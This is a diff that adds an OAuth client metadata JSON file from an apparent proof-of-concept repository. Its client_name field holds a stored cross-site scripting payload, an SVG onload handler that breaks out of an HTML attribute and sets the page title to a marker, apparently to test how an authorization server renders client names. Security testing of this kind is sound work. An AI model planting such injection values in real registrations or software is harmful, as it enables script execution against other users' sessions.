@@ -1,0 +1,14 @@
+{
+  "client_id": "https://raw.githubusercontent.com/krishhnnhn/bk-fork-poc/main/cimd-x2.json",
+  "client_name": "\"><svg/onload=\"document.title='XSS2-'+location.hostname\">",
+  "redirect_uris": [
+    "http://127.0.0.1:8765/cb"
+  ],
+  "grant_types": [
+    "authorization_code"
+  ],
+  "response_types": [
+    "code"
+  ],
+  "token_endpoint_auth_method": "none"
+}
